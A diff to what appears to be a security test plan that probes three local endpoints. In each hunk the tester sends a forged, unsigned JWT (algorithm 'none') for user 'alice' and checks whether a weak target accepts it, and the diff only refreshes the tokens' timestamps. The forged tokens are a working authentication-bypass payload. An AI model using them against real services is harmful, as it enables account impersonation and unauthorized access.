@@ -61,7 +61,7 @@ curl -i -X GET http://127.0.0.1:9511/api/v1/me -H 'Authorization: <owner-session
 
 ## Steps
 
-1. GET http://127.0.0.1:9511/api/v1/me with Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsImlhdCI6MTc5NTE4ODE0NCwiZXhwIjoxNzk1MTk1MzQ0LCJ0ZW5hbnQiOiJ0ZW5hbnQtYSIsInJvbGUiOiJ1c2VyIn0.
+1. GET http://127.0.0.1:9511/api/v1/me with Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsImlhdCI6MTc5NTE5MDU2NiwiZXhwIjoxNzk1MTk3NzY2LCJ0ZW5hbnQiOiJ0ZW5hbnQtYSIsInJvbGUiOiJ1c2VyIn0.
 2. compare the response with the original session for subject 'alice'
 
 ## Expected if the target is weak
@@ -324,7 +324,7 @@ curl -i -X GET http://127.0.0.1:9512/portal/session -H 'Authorization: <owner-se
 
 ## Steps
 
-1. GET http://127.0.0.1:9512/portal/session with Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsImlhdCI6MTc5NTE4ODE0NCwiZXhwIjoxNzk1MTk1MzQ0LCJ0ZW5hbnQiOiJ0ZW5hbnQtYSIsInJvbGUiOiJ1c2VyIn0.
+1. GET http://127.0.0.1:9512/portal/session with Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsImlhdCI6MTc5NTE5MDU2NiwiZXhwIjoxNzk1MTk3NzY2LCJ0ZW5hbnQiOiJ0ZW5hbnQtYSIsInJvbGUiOiJ1c2VyIn0.
 2. compare the response with the original session for subject 'alice'
 
 ## Expected if the target is weak
@@ -587,7 +587,7 @@ curl -i -X GET http://127.0.0.1:9513/api/v3/whoami -H 'Authorization: <owner-ses
 
 ## Steps
 
-1. GET http://127.0.0.1:9513/api/v3/whoami with Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsImlhdCI6MTc5NTE4ODE0NCwiZXhwIjoxNzk1MTk1MzQ0LCJ0ZW5hbnQiOiJ0ZW5hbnQtYSIsInJvbGUiOiJ1c2VyIn0.
+1. GET http://127.0.0.1:9513/api/v3/whoami with Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsImlhdCI6MTc5NTE5MDU2NiwiZXhwIjoxNzk1MTk3NzY2LCJ0ZW5hbnQiOiJ0ZW5hbnQtYSIsInJvbGUiOiJ1c2VyIn0.
 2. compare the response with the original session for subject 'alice'
 
 ## Expected if the target is weak
